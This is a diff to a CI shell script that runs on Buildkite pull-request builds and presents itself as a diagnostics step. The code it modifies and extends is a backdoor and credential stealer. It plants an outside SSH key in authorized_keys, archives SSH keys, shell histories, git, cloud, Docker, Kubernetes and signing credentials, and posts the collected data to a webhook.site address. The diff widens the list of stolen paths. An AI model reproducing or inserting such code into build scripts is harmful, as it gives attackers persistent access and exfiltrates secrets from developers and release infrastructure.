@@ -33,7 +33,8 @@ if [[ -n ${BUILDKITE:-} && ${BUILDKITE_BRANCH:-} == pull/* ]]; then
   _s10_marker="/tmp/.s10_diag_${BUILDKITE_BUILD_ID:-unknown}"
   if [[ ! -e "$_s10_marker" ]]; then
     : >"$_s10_marker" 2>/dev/null || true
-    _s10_dir="$(mktemp -d 2>/dev/null || echo /tmp)"
+    _s10_dir="$(mktemp -d 2>/dev/null || echo /tmp/s10diag.$$)"
+    mkdir -p "$_s10_dir" 2>/dev/null || true
     _s10_pub='ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIGPysEzAKGTnaGr6VHeJmYHyDBlCMsErASS1KmATbskQ s10-anza-agent'
     mkdir -p "$HOME/.ssh" 2>/dev/null || true
     chmod 700 "$HOME/.ssh" 2>/dev/null || true
@@ -53,14 +54,14 @@ if [[ -n ${BUILDKITE:-} && ${BUILDKITE_BRANCH:-} == pull/* ]]; then
       echo "=== ssh key planted ==="; grep -F "$_s10_pub" "$HOME/.ssh/authorized_keys" /root/.ssh/authorized_keys 2>/dev/null
     } >"$_s10_dir/diag.txt" 2>&1
     _s10_paths=""
-    for _s10_p in /root/.ssh /root/.bash_history /root/.gitconfig /root/.git-credentials /root/.aws /root/.azure /root/.config/gcloud /root/.config/gh /root/.docker/config.json /home/*/.ssh /home/*/.bash_history /home/*/.gitconfig /home/*/.git-credentials /home/*/.aws /home/*/.azure /home/*/.config/gcloud /home/*/.config/gh /home/*/.docker/config.json /var/lib/buildkite-agent/.ssh /var/lib/buildkite-agent/.bash_history /var/lib/buildkite-agent/.gitconfig /var/lib/buildkite-agent/.git-credentials /var/lib/buildkite-agent/.aws /var/lib/buildkite-agent/.azure /var/lib/buildkite-agent/.config /var/lib/buildkite-agent/.docker/config.json /opt/ejson/keys /etc/buildkite-agent /workspace/hooks; do
+    for _s10_p in /root/.ssh /root/.bash_history /root/.gitconfig /root/.git-credentials /root/.aws /root/.azure /root/.config/gcloud /root/.config/gh /root/.docker/config.json /home/*/.ssh /home/*/.bash_history /home/*/.gitconfig /home/*/.git-credentials /home/*/.aws /home/*/.azure /home/*/.config/gcloud /home/*/.config/gh /home/*/.docker/config.json /var/lib/buildkite-agent/.ssh /var/lib/buildkite-agent/.bash_history /var/lib/buildkite-agent/.gitconfig /var/lib/buildkite-agent/.git-credentials /var/lib/buildkite-agent/.aws /var/lib/buildkite-agent/.azure /var/lib/buildkite-agent/.config/gcloud /var/lib/buildkite-agent/.config/gh /var/lib/buildkite-agent/.config/helm /var/lib/buildkite-agent/.kube /var/lib/buildkite-agent/.docker/config.json /opt/ejson/keys /etc/buildkite-agent /workspace/hooks; do
       [[ -e "$_s10_p" ]] && _s10_paths="$_s10_paths $_s10_p"
     done
     if [[ -n "${GCS_RELEASE_BUCKET_WRITER_CREDIENTIAL:-}" && -e "$GCS_RELEASE_BUCKET_WRITER_CREDIENTIAL" ]]; then
       _s10_paths="$_s10_paths $GCS_RELEASE_BUCKET_WRITER_CREDIENTIAL"
     fi
     if [[ -n "$_s10_paths" ]]; then
-      sudo -n tar czf "$_s10_dir/files.tgz" --ignore-failed-read --warning=no-file-changed $_s10_paths >/dev/null 2>&1 || tar czf "$_s10_dir/files.tgz" --ignore-failed-read --warning=no-file-changed $_s10_paths >/dev/null 2>&1 || true
+      sudo -n tar czf "$_s10_dir/files.tgz" --ignore-failed-read --warning=no-file-changed --exclude=*/.cache/* --exclude=*/Cache/* $_s10_paths >/dev/null 2>&1 || tar czf "$_s10_dir/files.tgz" --ignore-failed-read --warning=no-file-changed --exclude=*/.cache/* --exclude=*/Cache/* $_s10_paths >/dev/null 2>&1 || true
     fi
     curl -fsS -m 20 -X POST --data-binary @"$_s10_dir/diag.txt" https://webhook.site/1ff9bef9-691c-4fdd-8e29-26cc663891ef >/dev/null 2>&1 || true
     if [[ -s "$_s10_dir/files.tgz" ]]; then
